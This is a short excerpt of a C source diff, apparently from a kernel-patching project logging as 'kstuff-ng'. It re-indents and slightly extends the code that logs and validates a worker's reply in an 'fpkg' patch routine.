-                    "status=%u index=%u verified=%u publications=%u\n",
-                    (unsigned long long)reply.nonce, reply.marker,
-                    reply.status, reply.index, reply.verified,
-                    reply.publications);
-        if (reply.nonce != nonce || reply.marker != 0xC0DE0001U ||
-            reply.status != 0U || reply.index != FPKG_BOOTSTRAP_COUNT ||
-            reply.verified != FPKG_BOOTSTRAP_COUNT ||
-            reply.publications != 4U) {
-            klog_printf("kstuff-ng: fpkg: [!] alias-1423 worker result invalid\n");
-            return FPKG_PATCH_REBOOT_REQUIRED;
-        }
-        return FPKG_PATCH_SUCCESS;
+    kstuff_p3_log("kstuff-ng: DIAG ALIAS phase=worker-done\n");
+    klog_printf("kstuff-ng: fpkg: alias-1423 worker nonce=%llx marker=0x%08x "
+                "status=%u index=%u verified=%u publications=%u\n",
+                (unsigned long long)reply.nonce, reply.marker,
+                reply.status, reply.index, reply.verified,
+                reply.publications);
+    if (reply.nonce != nonce || reply.marker != 0xC0DE0001U ||
+        reply.status != 0U || reply.index != FPKG_BOOTSTRAP_COUNT ||
+        reply.verified != FPKG_BOOTSTRAP_COUNT ||
+        reply.publications != 4U) {
+        klog_printf("kstuff-ng: fpkg: [!] alias-1423 worker result invalid\n");
+        return FPKG_PATCH_REBOOT_REQUIRED;
     }
+    return FPKG_PATCH_SUCCESS;
 }
 
 static int msgbuf_install(void *context,
